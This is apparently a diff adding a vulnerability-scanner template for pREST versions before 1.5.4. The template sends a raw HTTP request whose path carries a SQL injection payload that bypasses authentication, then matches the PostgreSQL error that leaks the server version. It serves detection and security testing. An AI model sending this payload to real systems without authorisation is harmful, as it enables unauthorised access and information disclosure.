@@ -1,0 +1,28 @@
+id: prest-sqli-auth-bypass
+info:
+  name: pREST < 1.5.4 - SQL Injection Via Authentication Bypass
+  severity: critical
+  tags:
+  - sqli
+  - prest
+  - auth-bypass
+  - vuln
+requests:
+- raw:
+  - 'GET /{{database}}/information_schema".tables)s%20where%201=version()::int--/auth HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - 'pq: invalid input syntax for type integer: \"PostgreSQL '
+  - type: word
+    part: all
+    condition: or
+    words:
+    - application/json
